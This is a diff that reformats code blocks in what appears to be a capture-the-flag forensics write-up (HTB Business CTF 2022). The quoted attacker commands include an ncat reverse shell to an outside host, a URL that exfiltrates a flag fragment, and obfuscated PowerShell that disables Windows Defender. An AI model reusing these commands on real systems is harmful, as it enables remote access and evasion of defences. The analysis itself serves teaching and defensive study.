@@ -37,7 +37,6 @@ The last part was a powershell line that contained an obfuscated command by enco
 If we decode that part, we get this (newline added by me for readability).
 
 ```powershell
-
 c:\\windows\\system32\\cmd.exe /c ncat www.windowsliveupdater.com 5476 \
                                     -e cmd.exe; $pt1=\"HTB{Zer0_DayZ_4Re_C0Ol_BuT_\"
 ```
@@ -53,7 +52,6 @@ We find 3 instances of it and one of them has a "pt2" parameter.
 <img src="/assets/img/HTB_Business_CTF_2022/lina_invitation/flag_part2.png" alt="The second part of the flag" class="center-image" />
 
 ```powershell
-
 http://windowsliveupdater.com?Pt2=RjBsbGluYV9oNHNf
 ```
 
@@ -69,16 +67,16 @@ If we look at the traffic on that port, we can see the attacker interacting with
 
 Two commands stand out from there: the powershell ones that have base64-encoded arguments.  
 The first one decodes to 
-```powershell
 
+```powershell
 . ( $enV:comSpec[4,24,25]-JOin'') ( ((("{2}{0}{7}{1}{11}{5}{6}{9}{10}{4}{8}{3}"-f \ 'ef',' ','Set-MpPr','ue','t','altime','Moni','erence','r','tor','ing $','-DisableRe')) -repLacE  'K35',[ChAR]36))
 ```
 
 Which after formatting becomes "Set-MpPreference -DisableRealtimeMonitoring $true", which is used to disable Windows Defender.
 
 The argument used for the second command decodes to:
-```powershell
 
+```powershell
 Iex ( ((("{2}{7}{6}{5}{9}{0}{8}{3}{10}{4}{1}" -f 'h','.exe','<#{0','!}','eas','A','t3=b33n_p','}p','3d','tc','#> .{1}winp'))-f  [Char]36,[Char]92))
 ```
 
